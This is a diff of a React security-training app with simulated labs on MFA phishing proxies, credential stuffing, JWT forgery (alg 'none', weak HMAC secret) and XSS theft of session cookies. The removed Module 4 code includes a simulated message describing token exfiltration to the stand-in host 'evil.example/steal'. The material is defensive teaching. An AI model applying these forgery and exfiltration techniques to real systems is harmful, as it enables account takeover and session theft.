+                { id: 'sms', label: 'SMS Code', tag: 'Weak' },
+                { id: 'totp', label: 'Authenticator App', tag: 'Relayable' },
+                { id: 'webauthn', label: 'FIDO2 Passkey', tag: 'Phish-Proof' }
+              ].map((m) => (
                 <button
-                  key={mode.id}
-                  onClick={() =>
-                    setThrottlingPolicy(mode.id as 'none' | 'hard_lockout' | 'progressive')
-                  }
-                  className={`py-1.5 px-2 rounded text-[11px] font-mono border transition-colors ${
-                    throttlingPolicy === mode.id
-                      ? mode.id === 'progressive'
-                        ? 'bg-emerald-500/20 text-emerald-300 border-emerald-500/40'
-                        : mode.id === 'hard_lockout'
-                        ? 'bg-amber-500/20 text-amber-300 border-amber-500/40'
-                        : 'bg-rose-500/20 text-rose-300 border-rose-500/40'
-                      : 'bg-slate-900 text-slate-400 border-slate-800 hover:text-slate-200'
+                  key={m.id}
+                  onClick={() => {
+                    setMfaType(m.id as MfaMethod);
+                    setTested(false);
+                  }}
+                  className={`p-3 rounded-xl border text-left transition-all ${
+                    mfaType === m.id
+                      ? 'bg-cyan-500/15 border-cyan-400 text-white'
+                      : 'bg-slate-950 border-slate-800 text-slate-400 hover:border-slate-700'
                   }`}
                 >
-                  {mode.label}
+                  <div className="font-bold text-xs">{m.label}</div>
+                  <div className="font-mono text-[10px] text-cyan-300 mt-0.5">{m.tag}</div>
                 </button>
               ))}
             </div>
-            <p className="text-[11px] text-slate-400">
-              {throttlingPolicy === 'hard_lockout'
-                ? 'Warning: Static lockouts after 5 failures let attackers intentionally lock out VIP/traveling users (DoS).'
-                : throttlingPolicy === 'progressive'
-                ? 'Optimal: Applies IP/ASN exponential backoff (HTTP 429) without locking legitimate user accounts.'
-                : 'Unprotected: Attackers can spray thousands of credentials per minute.'}
-            </p>
           </div>
 
-          {/* Control 3: Risk-Based Step-Up MFA */}
-          <div className="bg-slate-950/80 border border-slate-800 rounded-lg p-3.5 space-y-1.5">
-            <div className="flex items-center justify-between">
-              <span className="text-xs font-bold text-slate-200 flex items-center gap-1.5">
-                <Users className="w-3.5 h-3.5 text-purple-400" />
-                3. Risk-Based Step-Up Verification
-              </span>
+          <button
+            onClick={runLogin}
+            className="w-full py-3 px-4 rounded-xl bg-cyan-500 hover:bg-cyan-400 text-slate-950 font-bold text-sm flex items-center justify-center gap-2 transition-colors"
+          >
+            <Play className="w-4 h-4 fill-current" />
+            Test Login Attempt
+          </button>
+        </div>
+
+        {/* Result Box */}
+        <div className="lg:col-span-6 bg-slate-900 border border-slate-800 rounded-2xl p-5 flex flex-col justify-center">
+          {!tested ? (
+            <div className="text-center space-y-2 py-8">
+              <Smartphone className="w-10 h-10 text-slate-600 mx-auto" />
+              <div className="text-sm font-medium text-slate-300">
+                Click "Test Login Attempt" to see what happens to your session.
+              </div>
+            </div>
+          ) : isBlocked ? (
+            <div className="bg-emerald-950/30 border border-emerald-500/40 rounded-xl p-5 space-y-2">
+              <div className="flex items-center gap-2 text-emerald-300 font-bold text-base">
+                <ShieldCheck className="w-6 h-6 text-emerald-400 shrink-0" />
+                <span>
+                  {isPhishingSite
+                    ? 'Attack Blocked! Passkey Verified Domain Origin'
+                    : 'Safe Login on Official Domain'}
+                </span>
+              </div>
+              <p className="text-xs sm:text-sm text-slate-200 leading-relaxed">
+                {isPhishingSite
+                  ? 'Your FIDO2 Passkey cryptographically signed "auth-lab-sso.example". The real server requires "sso.auth-lab.local" and immediately rejected the fake proxy!'
+                  : 'You connected directly to sso.auth-lab.local with no attacker proxy present.'}
+              </p>
+            </div>
+          ) : (
+            <div className="bg-rose-950/30 border border-rose-500/40 rounded-xl p-5 space-y-2">
+              <div className="flex items-center gap-2 text-rose-300 font-bold text-base">
+                <ShieldAlert className="w-6 h-6 text-rose-400 shrink-0" />
+                <span>Session Hijacked by Phishing Proxy!</span>
+              </div>
+              <p className="text-xs sm:text-sm text-slate-200 leading-relaxed">
+                Even though you entered a valid {mfaType.toUpperCase()} code, the fake website forwarded it to the real server in real time and stole your logged-in session cookie.
+              </p>
+            </div>
+          )}
+        </div>
+      </div>
+    </div>
+  );
+}
+
+// ============================================================================
+// LAB 03: LOGIN RATE-LIMITING & CREDENTIAL STUFFING
+// ============================================================================
+
+function LabThreeRateLimiting({
+  progress,
+  onMarkProgress
+}: {
+  progress: LabCompletionState;
+  onMarkProgress: (key: keyof LabCompletionState) => void;
+}) {
+  const [defenseMode, setDefenseMode] = useState<'none' | 'lockout' | 'smart_shield'>('none');
+  const [botRunning, setBotRunning] = useState<boolean>(false);
+  const [blockedAttacks, setBlockedAttacks] = useState<number>(0);
+  const [hackedAccounts, setHackedAccounts] = useState<number>(0);
+  const [travelerResult, setTravelerResult] = useState<string>('Not tested yet');
+
+  useEffect(() => {
+    if (!botRunning) return;
+    const id = setInterval(() => {
+      if (defenseMode === 'none') {
+        setHackedAccounts((c) => c + 1);
+      } else {
+        setBlockedAttacks((c) => c + 5);
+        onMarkProgress('m3AttackBlocked');
+      }
+    }, 450);
+    return () => clearInterval(id);
+  }, [botRunning, defenseMode]);
+
+  const testTraveler = () => {
+    if (defenseMode === 'lockout') {
+      setTravelerResult('LOCKED OUT! (Botnet triggered hard account lock — Denial of Service)');
+    } else if (defenseMode === 'smart_shield') {
+      setTravelerResult('ALLOWED! (IP throttled, traveler passed quick MFA check)');
+      onMarkProgress('m3TravelerSafe');
+    } else {
+      setTravelerResult('ALLOWED (No defense active)');
+      onMarkProgress('m3TravelerSafe');
+    }
+  };
+
+  return (
+    <div className="space-y-6">
+      <LabHeaderCard
+        badge="Lab 03 // Botnet Defense & Availability"
+        title="Stopping Password-Stuffing Bots Without Locking Out Real Users"
+        subtitle="Attackers replay leaked passwords thousands of times per minute. Hard account lockouts let attackers lock out your employees on purpose—use smart IP rate-limiting instead."
+        steps={[
+          'Start the Botnet Attack with "No Defense" to see accounts hacked',
+          'Switch to "Smart Rate-Limit + Step-Up MFA" to block the botnet',
+          'Click "Test Traveling Employee" to confirm real users still get in'
+        ]}
+        objectives={[
+          { label: 'Block botnet login flood', done: progress.m3AttackBlocked },
+          { label: 'Let traveling employee sign in safely', done: progress.m3TravelerSafe }
+        ]}
+      />
+
+      {/* INTERACTIVE SVG TRAFFIC DIAGRAM */}
+      <div className="bg-slate-900 border border-slate-800 rounded-2xl p-4">
+        <div className="text-[11px] font-mono uppercase tracking-wider text-slate-400 mb-2">
+          Live Traffic Filtering Diagram
+        </div>
+        <svg viewBox="0 0 860 185" className="w-full h-auto max-h-48 select-none">
+          {/* Top Source: Botnet */}
+          <rect x="20" y="18" width="185" height="62" rx="10" fill="#23101c" stroke="#f43f5e" strokeWidth="1.5" />
+          <text x="112" y="44" textAnchor="middle" fill="#fda4af" fontSize="12" fontWeight="bold" fontFamily="monospace">
+            Botnet Flood
+          </text>
+          <text x="112" y="64" textAnchor="middle" fill="#f43f5e" fontSize="10" fontFamily="monospace">
+            {botRunning ? 'ACTIVE (500 req/min)' : 'Idle'}
+          </text>
+
+          {/* Bottom Source: Legitimate Traveler */}
+          <rect x="20" y="105" width="185" height="62" rx="10" fill="#0f172a" stroke="#38bdf8" strokeWidth="1.5" />
+          <text x="112" y="131" textAnchor="middle" fill="#7dd3fc" fontSize="12" fontWeight="bold" fontFamily="monospace">
+            Traveling Employee
+          </text>
+          <text x="112" y="151" textAnchor="middle" fill="#cbd5e1" fontSize="10" fontFamily="monospace">
+            alice (Airport Wi-Fi)
+          </text>
+
+          {/* Lines to Shield */}
+          <line x1="205" y1="49" x2="345" y2="85" stroke="#f43f5e" strokeWidth="2" />
+          <line x1="205" y1="136" x2="345" y2="100" stroke="#38bdf8" strokeWidth="2" />
+
+          {/* Center Shield */}
+          <rect
+            x="350"
+            y="36"
+            width="210"
+            height="112"
+            rx="14"
+            fill={defenseMode === 'smart_shield' ? '#06281e' : defenseMode === 'lockout' ? '#271a0c' : '#1e293b'}
+            stroke={defenseMode === 'smart_shield' ? '#10b981' : defenseMode === 'lockout' ? '#f59e0b' : '#64748b'}
+            strokeWidth="2"
+          />
+          <text x="455" y="72" textAnchor="middle" fill="#ffffff" fontSize="12" fontWeight="bold" fontFamily="monospace">
+            {defenseMode === 'smart_shield'
+              ? 'SMART RATE-LIMIT SHIELD'
+              : defenseMode === 'lockout'
+              ? 'HARD ACCOUNT LOCKOUT'
+              : 'NO FIREWALL SHIELD'}
+          </text>
+          <text x="455" y="96" textAnchor="middle" fill="#cbd5e1" fontSize="10" fontFamily="monospace">
+            {defenseMode === 'smart_shield'
+              ? '429 Throttle Bots + Step-Up MFA'
+              : defenseMode === 'lockout'
+              ? 'Locks ALL users after 5 tries'
+              : 'All requests pass straight through'}
+          </text>
+
+          {/* Line to Server */}
+          <line x1="560" y1="92" x2="665" y2="92" stroke="#10b981" strokeWidth="2.5" />
+
+          {/* Right: Login Server */}
+          <rect x="670" y="42" width="170" height="100" rx="12" fill="#0f172a" stroke="#10b981" strokeWidth="1.5" />
+          <text x="755" y="76" textAnchor="middle" fill="#e2e8f0" fontSize="12" fontWeight="bold" fontFamily="monospace">
+            POST /login API
+          </text>
+          <text x="755" y="98" textAnchor="middle" fill="#10b981" fontSize="10" fontFamily="monospace">
+            Blocked: {blockedAttacks}
+          </text>
+          <text x="755" y="116" textAnchor="middle" fill="#f43f5e" fontSize="10" fontFamily="monospace">
+            Hacked: {hackedAccounts}
+          </text>
+        </svg>
+      </div>
+
+      {/* CONTROLS */}
+      <div className="grid grid-cols-1 lg:grid-cols-12 gap-6">
+        <div className="lg:col-span-6 bg-slate-900 border border-slate-800 rounded-2xl p-5 space-y-4">
+          <div className="text-xs font-bold uppercase tracking-wider text-slate-300">
+            Select Login Defense Policy
+          </div>
+          <div className="space-y-2">
+            {[
+              {
+                id: 'none',
+                title: '1. No Protection (Open)',
+                desc: 'Bots can guess unlimited passwords without delay.'
+              },
+              {
+                id: 'lockout',
+                title: '2. Hard Account Lockout (Flawed)',
+                desc: 'Locks accounts after 5 fails—lets bots lock out legitimate employees!'
+              },
+              {
+                id: 'smart_shield',
+                title: '3. Smart Rate-Limit + Step-Up MFA (Best)',
+                desc: 'Slows down attacker IPs (HTTP 429) while letting real travelers verify via MFA.'
+              }
+            ].map((item) => (
               <button
-                onClick={() => setRiskStepUpEnabled(!riskStepUpEnabled)}
-                className={`px-2.5 py-1 rounded text-xs font-mono font-semibold transition-colors ${
-                  riskStepUpEnabled
-                    ? 'bg-emerald-500/20 text-emerald-300 border border-emerald-500/40'
-                    : 'bg-slate-800 text-slate-400 border border-slate-700'
+                key={item.id}
+                onClick={() => setDefenseMode(item.id as 'none' | 'lockout' | 'smart_shield')}
+                className={`w-full p-3 rounded-xl border text-left transition-all ${
+                  defenseMode === item.id
+                    ? 'bg-cyan-500/15 border-cyan-400 text-white'
+                    : 'bg-slate-950 border-slate-800 text-slate-400 hover:border-slate-700'
                 }`}
               >
-                {riskStepUpEnabled ? 'ENABLED' : 'OFF'}
+                <div className="font-bold text-xs sm:text-sm">{item.title}</div>
+                <div className="text-xs opacity-80 mt-0.5">{item.desc}</div>
               </button>
-            </div>
-            <p className="text-[11px] text-slate-400">
-              Triggers WebAuthn/MFA step-up challenge when sign-ins originate from unfamiliar ASNs or geolocations.
-            </p>
+            ))}
           </div>
         </div>
 
-        {/* RIGHT: LIVE SOC TELEMETRY & TRAFFIC SIMULATOR */}
-        <div className="lg:col-span-7 bg-slate-900 border border-slate-800 rounded-xl p-5 flex flex-col justify-between space-y-4">
-          {/* Action Toolbar */}
-          <div className="flex flex-wrap items-center justify-between gap-2 border-b border-slate-800 pb-3">
-            <div className="flex flex-wrap items-center gap-2">
+        <div className="lg:col-span-6 bg-slate-900 border border-slate-800 rounded-2xl p-5 flex flex-col justify-between space-y-4">
+          <div className="space-y-3">
+            <div className="text-xs font-bold uppercase tracking-wider text-slate-300">
+              Run Traffic Simulations
+            </div>
+            <div className="flex flex-wrap gap-2">
               <button
-                onClick={() => setIsStuffingActive(!isStuffingActive)}
-                className={`flex items-center gap-2 px-3.5 py-2 rounded-lg font-bold text-xs transition-all ${
-                  isStuffingActive
-                    ? 'bg-rose-600 hover:bg-rose-500 text-white'
+                onClick={() => setBotRunning(!botRunning)}
+                className={`flex-1 py-2.5 px-4 rounded-xl font-bold text-xs sm:text-sm flex items-center justify-center gap-2 ${
+                  botRunning
+                    ? 'bg-rose-600 text-white'
                     : 'bg-amber-500 hover:bg-amber-400 text-slate-950'
                 }`}
               >
-                {isStuffingActive ? (
-                  <>
-                    <Square className="w-3.5 h-3.5 fill-current" />
-                    Stop Stuffing Attack
-                  </>
-                ) : (
-                  <>
-                    <Play className="w-3.5 h-3.5 fill-current" />
-                    Launch Credential Stuffing Burst
-                  </>
-                )}
+                {botRunning ? <Square className="w-4 h-4 fill-current" /> : <Play className="w-4 h-4 fill-current" />}
+                {botRunning ? 'Stop Botnet' : 'Start Botnet Attack'}
               </button>
 
               <button
-                onClick={simulateTravelingEmployeeLogin}
-                className="flex items-center gap-2 px-3.5 py-2 rounded-lg font-semibold text-xs bg-cyan-500/15 hover:bg-cyan-500/25 text-cyan-300 border border-cyan-500/40 transition-colors"
+                onClick={testTraveler}
+                className="flex-1 py-2.5 px-4 rounded-xl bg-cyan-500/20 hover:bg-cyan-500/30 text-cyan-300 border border-cyan-500/40 font-bold text-xs sm:text-sm flex items-center justify-center gap-2"
               >
-                <Plane className="w-3.5 h-3.5" />
-                Test Traveling Employee Login
+                <Plane className="w-4 h-4" />
+                Test Traveling Employee
               </button>
             </div>
+          </div>
 
-            <button
-              onClick={resetSocMetrics}
-              className="px-2.5 py-1.5 rounded text-xs font-mono text-slate-400 hover:text-slate-200 bg-slate-950 border border-slate-800"
+          <div className="grid grid-cols-2 gap-3">
+            <div className="bg-slate-950 border border-slate-800 rounded-xl p-3">
+              <div className="text-[11px] text-emerald-400 font-semibold">Attacks Blocked</div>
+              <div className="font-mono text-2xl font-bold text-white">{blockedAttacks}</div>
+            </div>
+            <div className="bg-slate-950 border border-slate-800 rounded-xl p-3">
+              <div className="text-[11px] text-rose-400 font-semibold">Accounts Compromised</div>
+              <div className="font-mono text-2xl font-bold text-rose-400">{hackedAccounts}</div>
+            </div>
+          </div>
+
+          <div className="bg-slate-950 border border-slate-800 rounded-xl p-3 text-xs">
+            <span className="text-slate-400 font-semibold">Traveler Status: </span>
+            <span
+              className={`font-mono font-bold ${
+                travelerResult.includes('LOCKED')
+                  ? 'text-rose-400'
+                  : travelerResult.includes('ALLOWED')
+                  ? 'text-emerald-400'
+                  : 'text-slate-300'
+              }`}
             >
-              Clear Logs
-            </button>
-          </div>
-
-          {/* Live Counters */}
-          <div className="grid grid-cols-2 sm:grid-cols-4 gap-3">
-            <div className="bg-slate-950 border border-slate-800 rounded-lg p-2.5">
-              <div className="text-[10px] uppercase text-slate-500 font-semibold">Total Logins</div>
-              <div className="font-mono text-lg font-bold text-white">{totalRequests}</div>
-            </div>
-            <div className="bg-slate-950 border border-slate-800 rounded-lg p-2.5">
-              <div className="text-[10px] uppercase text-emerald-400 font-semibold">
-                Blocked / Throttled
-              </div>
-              <div className="font-mono text-lg font-bold text-emerald-300">{blockedCount}</div>
-            </div>
-            <div className="bg-slate-950 border border-slate-800 rounded-lg p-2.5">
-              <div className="text-[10px] uppercase text-rose-400 font-semibold">
-                Account Takeovers
-              </div>
-              <div className="font-mono text-lg font-bold text-rose-400">{compromisedCount}</div>
-            </div>
-            <div className="bg-slate-950 border border-slate-800 rounded-lg p-2.5">
-              <div className="text-[10px] uppercase text-cyan-400 font-semibold">Traveler UX</div>
-              <div className="font-mono text-xs font-bold mt-1.5">
-                {travelerStatus === 'idle' && <span className="text-slate-500">Not Tested</span>}
-                {travelerStatus === 'allowed' && (
-                  <span className="text-emerald-400">200 OK (Allowed)</span>
-                )}
-                {travelerStatus === 'stepup_verified' && (
-                  <span className="text-cyan-300">200 OK (Step-Up)</span>
-                )}
-                {travelerStatus === 'locked_out_dos' && (
-                  <span className="text-rose-400">423 LOCKED (DoS!)</span>
-                )}
-              </div>
-            </div>
-          </div>
-
-          {/* Live Auth Log Stream */}
-          <div className="bg-slate-950 border border-slate-800 rounded-lg p-3 h-64 overflow-y-auto font-mono text-[11px] space-y-1.5">
-            {logs.length === 0 ? (
-              <div className="text-slate-500 text-center py-12">
-                No authentication events recorded. Start a burst or test a traveler login.
-              </div>
-            ) : (
-              logs.map((log) => {
-                const rowColor =
-                  log.category === 'compromised' || log.category === 'legit_dos'
-                    ? 'text-rose-300 bg-rose-950/30 border-rose-500/30'
-                    : log.category === 'stepup'
-                    ? 'text-cyan-300 bg-cyan-950/25 border-cyan-500/30'
-                    : log.category === 'legit_ok'
-                    ? 'text-emerald-300 bg-emerald-950/25 border-emerald-500/30'
-                    : 'text-slate-300 bg-slate-900/70 border-slate-800/80';
-
-                return (
-                  <div
-                    key={log.id}
-                    className={`px-2.5 py-1.5 rounded border flex flex-wrap items-center justify-between gap-2 ${rowColor}`}
-                  >
-                    <div className="flex items-center gap-2">
-                      <span className="text-slate-500">{log.timestamp}</span>
-                      <span className="font-bold">{log.method}</span>
-                      <span>{log.endpoint}</span>
-                      <span className="text-amber-300">user={log.user}</span>
-                      <span className="text-slate-400">ip={log.ip}</span>
-                    </div>
-                    <div className="flex items-center gap-2">
-                      <span className="font-bold">status={log.status}</span>
-                      <span className="opacity-90">reason={log.reason}</span>
-                    </div>
-                  </div>
-                );
-              })
-            )}
-          </div>
-
-          <div className="flex items-start gap-2 text-[11px] text-slate-400 bg-slate-950/70 border border-slate-800 rounded-lg p-2.5">
-            <Info className="w-4 h-4 text-cyan-400 shrink-0 mt-0.5" />
-            <span>
-              <strong>Recommended Defense-in-Depth:</strong> Enable <strong>k-Anonymity Breach Checks</strong> + <strong>429 Progressive Backoff</strong> + <strong>Risk-Based Step-Up Verification</strong>, then test both the botnet burst and the traveling employee login.
+              {travelerResult}
             </span>
           </div>
         </div>
@@ -1999,720 +1225,855 @@ function ModuleThreeSocConsole({
 }
 
 // ============================================================================
-// MODULE 4: SESSION HIJACKING, JWT SECURITY & TOKEN ROTATION
+// LAB 04: JWT & COOKIE PROTECTION
 // ============================================================================
 
-interface ModuleFourEventLog {
-  id: string;
-  timestamp: string;
-  endpoint: string;
-  status: number;
-  detail: string;
-  severity: 'vulnerable' | 'blocked' | 'info';
-}
-
-function ModuleFourSessionJwtLab({
+function LabFourJwtCookies({
   progress,
   onMarkProgress
 }: {
   progress: LabCompletionState;
   onMarkProgress: (key: keyof LabCompletionState) => void;
 }) {
-  // Part A: JWT Inspector & Tampering Lab State
-  const [jwtAttackMode, setJwtAttackMode] = useState<'none_alg' | 'weak_secret'>('none_alg');
-  const [tamperedRole, setTamperedRole] = useState<'student' | 'admin'>('admin');
-  const [enforceAlgWhitelist, setEnforceAlgWhitelist] = useState<boolean>(false);
-  const [strongSigningKey, setStrongSigningKey] = useState<boolean>(false);
-  const [jwtVerdict, setJwtVerdict] = useState<{
-    status: number;
-    title: string;
-    message: string;
-    compromised: boolean;
-  } | null>(null);
+  const [verifyJwtSignature, setVerifyJwtSignature] = useState<boolean>(false);
+  const [jwtStatus, setJwtStatus] = useState<'idle' | 'hacked' | 'blocked'>('idle');
 
-  // Part B: XSS Cookie Theft & Refresh Token Rotation State
-  const [cookieDefenseMode, setCookieDefenseMode] = useState<'insecure_storage' | 'httponly_secure'>(
-    'insecure_storage'
-  );
-  const [refreshRotationEnabled, setRefreshRotationEnabled] = useState<boolean>(false);
-  const [tokenGeneration, setTokenGeneration] = useState<number>(1);
-  const [stolenTokenGen, setStolenTokenGen] = useState<number | null>(null);
-  const [familyRevoked, setFamilyRevoked] = useState<boolean>(false);
-  const [sessionVerdict, setSessionVerdict] = useState<{
-    status: number;
-    title: string;
-    message: string;
-    compromised: boolean;
-  } | null>(null);
+  const [httpOnlyCookie, setHttpOnlyCookie] = useState<boolean>(false);
+  const [cookieStatus, setCookieStatus] = useState<'idle' | 'stolen' | 'blocked'>('idle');
 
-  // Live Security Event Log for Module 04
-  const [eventLogs, setEventLogs] = useState<ModuleFourEventLog[]>([
-    {
-      id: 'm4-init',
-      timestamp: '11:15:02Z',
-      endpoint: 'POST /auth/token',
-      status: 200,
-      detail: 'Issued initial JWT (sub=u_8841, role=student) & refresh_token_gen=1',
-      severity: 'info'
-    }
-  ]);
-
-  const appendEventLog = (
-    endpoint: string,
-    status: number,
-    detail: string,
-    severity: 'vulnerable' | 'blocked' | 'info'
-  ) => {
-    const ts = new Date().toISOString().split('T')[1].slice(0, 8) + 'Z';
-    setEventLogs((prev) => [
-      {
-        id: `${Date.now()}-${Math.random().toString(36).slice(2, 6)}`,
-        timestamp: ts,
-        endpoint,
-        status,
-        detail,
-        severity
-      },
-      ...prev.slice(0, 24)
-    ]);
-  };
-
-  // Construct live decoded JWT parts
-  const headerObj = useMemo(() => {
-    if (jwtAttackMode === 'none_alg') {
-      return { alg: 'none', typ: 'JWT' };
-    }
-    return { alg: strongSigningKey ? 'RS256' : 'HS256', typ: 'JWT' };
-  }, [jwtAttackMode, strongSigningKey]);
-
-  const payloadObj = useMemo(
-    () => ({
-      sub: 'u_8841',
-      user: 'alice',
-      role: tamperedRole,
-      iat: 1796209200,
-      exp: 1796212800
-    }),
-    [tamperedRole]
-  );
-
-  const signaturePreview = useMemo(() => {
-    if (jwtAttackMode === 'none_alg') {
-      return '';
-    }
-    const base = `${encodeBase64Url(headerObj)}.${encodeBase64Url(payloadObj)}`;
-    const secretTag = strongSigningKey ? 'RSA_2048_PRIVATE_KEY' : 'secret123';
-    return simulateFastHexHash(`${base}:${secretTag}`, 32);
-  }, [jwtAttackMode, headerObj, payloadObj, strongSigningKey]);
-
-  // Execute JWT Forgery / Verification Test
-  const testForgedJwt = () => {
-    if (jwtAttackMode === 'none_alg') {
-      if (!enforceAlgWhitelist) {
-        const result = {
-          status: 200,
-          title: '200 OK — Admin Access Granted [VULNERABLE]',
-          message:
-            'Server accepted unsigned header ("alg": "none") without verifying a cryptographic signature, trusting role="admin"!',
-          compromised: true
-        };
-        setJwtVerdict(result);
-        appendEventLog(
-          'GET /api/admin/users',
-          200,
-          'JWT alg="none" accepted! Privilege escalation to role=admin',
-          'vulnerable'
-        );
-      } else {
-        const result = {
-          status: 401,
-          title: '401 Unauthorized — Algorithm Rejected [BLOCKED]',
-          message:
-            'Strict algorithm allowlist rejected "alg": "none". Tokens must be signed with RS256/ES256.',
-          compromised: false
-        };
-        setJwtVerdict(result);
-        appendEventLog(
-          'GET /api/admin/users',
-          401,
-          'Blocked JWT tampering: alg="none" violates server allowlist',
-          'blocked'
-        );
-        if (tamperedRole === 'admin') {
-          onMarkProgress('module4BlockedJwtTamper');
-        }
-      }
+  const testForgedAdminToken = () => {
+    if (verifyJwtSignature) {
+      setJwtStatus('blocked');
+      onMarkProgress('m4JwtBlocked');
     } else {
-      if (!strongSigningKey) {
-        const result = {
-          status: 200,
-          title: '200 OK — Forged HS256 Signature Accepted [VULNERABLE]',
-          message:
-            'Attacker cracked the weak HMAC secret ("secret123") offline in 0.4s and signed a forged token with role="admin".',
-          compromised: true
-        };
-        setJwtVerdict(result);
-        appendEventLog(
-          'GET /api/admin/users',
-          200,
-          'Weak HS256 secret cracked ("secret123") -> Forged admin JWT accepted',
-          'vulnerable'
-        );
-      } else {
-        const result = {
-          status: 401,
-          title: '401 Unauthorized — Invalid Signature [BLOCKED]',
-          message:
-            'Attacker forged signature using guessed HMAC secret, but server verified against its 2048-bit RS256 public key and rejected the token.',
-          compromised: false
-        };
-        setJwtVerdict(result);
-        appendEventLog(
-          'GET /api/admin/users',
-          401,
-          'Blocked forged JWT: RS256 cryptographic signature verification failed',
-          'blocked'
-        );
-        if (tamperedRole === 'admin') {
-          onMarkProgress('module4BlockedJwtTamper');
-        }
-      }
+      setJwtStatus('hacked');
     }
   };
 
-  // Part B Actions: Simulate XSS Exfiltration & Refresh Token Replay
-  const simulateXssPayload = () => {
-    if (cookieDefenseMode === 'insecure_storage') {
-      setStolenTokenGen(tokenGeneration);
-      setSessionVerdict({
-        status: 200,
-        title: 'XSS Exfiltration Succeeded — Token Stolen [VULNERABLE]',
-        message: `document.cookie / localStorage exposed refresh_token_gen=${tokenGeneration} to https://evil.example/steal! Attacker now holds a copy.`,
-        compromised: true
-      });
-      appendEventLog(
-        'XSS -> GET evil.example/steal',
-        200,
-        `Exfiltrated readable token (refresh_token_gen=${tokenGeneration}) from browser JS context`,
-        'vulnerable'
-      );
+  const testXssCookieTheft = () => {
+    if (httpOnlyCookie) {
+      setCookieStatus('blocked');
+      onMarkProgress('m4CookieBlocked');
     } else {
-      setSessionVerdict({
-        status: 403,
-        title: 'XSS Cookie Read Blocked — HttpOnly Active [BLOCKED]',
-        message:
-          'document.cookie returned "" (empty string). HttpOnly + Secure + SameSite=Strict prevented JavaScript from reading the session cookie.',
-        compromised: false
-      });
-      appendEventLog(
-        'XSS -> document.cookie',
-        403,
-        'HttpOnly flag blocked JS access to refresh_token cookie',
-        'blocked'
-      );
-      onMarkProgress('module4BlockedSessionTheft');
+      setCookieStatus('stolen');
     }
-  };
-
-  const simulateLegitimateRefresh = () => {
-    if (familyRevoked) {
-      setSessionVerdict({
-        status: 401,
-        title: '401 Unauthorized — Session Family Revoked',
-        message:
-          'Entire token family was invalidated after reuse detection. User must re-authenticate with MFA.',
-        compromised: false
-      });
-      return;
-    }
-
-    const nextGen = tokenGeneration + 1;
-    setTokenGeneration(nextGen);
-    setSessionVerdict({
-      status: 200,
-      title: refreshRotationEnabled
-        ? `Rotated Refresh Token -> Gen #${nextGen}`
-        : `Refreshed Access Token (Static Gen #${tokenGeneration})`,
-      message: refreshRotationEnabled
-        ? `Old refresh token Gen #${tokenGeneration} invalidated; new single-use Gen #${nextGen} issued.`
-        : 'Rotation is OFF: old refresh token remains valid alongside any stolen copies.',
-      compromised: false
-    });
-    appendEventLog(
-      'POST /auth/refresh (Legit User)',
-      200,
-      refreshRotationEnabled
-        ? `Rotated refresh_token_gen=${tokenGeneration} -> gen=${nextGen}`
-        : `Issued new access token without rotating gen=${tokenGeneration}`,
-      'info'
-    );
-  };
-
-  const simulateAttackerReplay = () => {
-    const replayGen = stolenTokenGen ?? 1;
-
-    if (familyRevoked) {
-      setSessionVerdict({
-        status: 401,
-        title: '401 Unauthorized — Token Family Already Revoked [BLOCKED]',
-        message: 'Attacker replay rejected; session family remains locked until fresh MFA login.',
-        compromised: false
-      });
-      return;
-    }
-
-    if (refreshRotationEnabled && replayGen < tokenGeneration) {
-      setFamilyRevoked(true);
-      setSessionVerdict({
-        status: 401,
-        title: '401 REUSE DETECTED — Entire Token Family Revoked [BLOCKED]',
-        message: `Attacker replayed spent refresh token Gen #${replayGen} (current is Gen #${tokenGeneration}). Server detected replay, revoked the entire session family, and terminated the attacker!`,
-        compromised: false
-      });
-      appendEventLog(
-        'POST /auth/refresh (Attacker Replay)',
-        401,
-        `CRITICAL: Spent token gen=${replayGen} replayed! Revoked entire session family`,
-        'blocked'
-      );
-      onMarkProgress('module4BlockedSessionTheft');
-    } else {
-      setSessionVerdict({
-        status: 200,
-        title: '200 OK — Attacker Hijacked Session via Token Replay [VULNERABLE]',
-        message:
-          refreshRotationEnabled
-            ? `Attacker used Gen #${replayGen} before the legitimate user rotated it. Try clicking "Legitimate Client Refresh" first to trigger rotation, then replay the stolen token!`
-            : `Without Refresh Token Rotation, stolen Gen #${replayGen} never expires on use—attacker minted a fresh admin access token.`,
-        compromised: true
-      });
-      appendEventLog(
-        'POST /auth/refresh (Attacker Replay)',
-        200,
-        `Attacker minted valid access token using stolen refresh_token_gen=${replayGen}`,
-        'vulnerable'
-      );
-    }
-  };
-
-  const resetSessionLab = () => {
-    setTokenGeneration(1);
-    setStolenTokenGen(null);
-    setFamilyRevoked(false);
-    setSessionVerdict(null);
-    appendEventLog('POST /auth/login (Reset)', 200, 'Reset session family to refresh_token_gen=1', 'info');
   };
 
   return (
     <div className="space-y-6">
-      {/* MODULE 04 HEADER & OBJECTIVES */}
-      <div className="bg-slate-900/90 border border-slate-800 rounded-xl p-4 sm:p-5 flex flex-col lg:flex-row lg:items-center justify-between gap-4">
-        <div className="space-y-1">
-          <div className="flex items-center gap-2 text-cyan-400 text-xs font-mono uppercase tracking-wider">
-            <FileCode2 className="w-4 h-4" />
-            <span>Module 04 // Post-Authentication Token &amp; Session Hardening</span>
-          </div>
-          <h2 className="text-lg sm:text-xl font-bold text-white">
-            Session Hijacking, JWT Security &amp; Refresh Token Rotation
-          </h2>
-          <p className="text-xs sm:text-sm text-slate-400 max-w-3xl">
-            Once a user authenticates, attackers target bearer tokens and session cookies. Inspect decoded JWT claims, test <span className="font-mono text-amber-300">alg: &quot;none&quot;</span> and weak HMAC forgeries, and defend sessions against XSS theft with <span className="font-mono text-emerald-300">HttpOnly</span> cookies and rotating refresh tokens.
-          </p>
-        </div>
+      <LabHeaderCard
+        badge="Lab 04 // Tokens & Browser Sessions"
+        title="Protecting JWT Tokens & Session Cookies From Tampering and XSS"
+        subtitle="After logging in, apps keep you signed in using JWT tokens or cookies. Learn why servers must verify cryptographic signatures and lock cookies with HttpOnly."
+        steps={[
+          'Turn ON "Verify RS256 Signature" and test a forged Admin JWT',
+          'Turn ON "HttpOnly + Secure Cookie" and run the XSS theft probe',
+          'Confirm both token forgery and cookie theft are blocked'
+        ]}
+        objectives={[
+          { label: 'Block forged role="admin" JWT', done: progress.m4JwtBlocked },
+          { label: 'Block XSS script from reading cookie', done: progress.m4CookieBlocked }
+        ]}
+      />
 
-        {/* Checklist */}
-        <div className="bg-slate-950/90 border border-slate-800 rounded-lg p-3 space-y-1.5 min-w-[285px]">
-          <div className="text-[11px] font-semibold uppercase tracking-wider text-slate-400">
-            Module Objectives
-          </div>
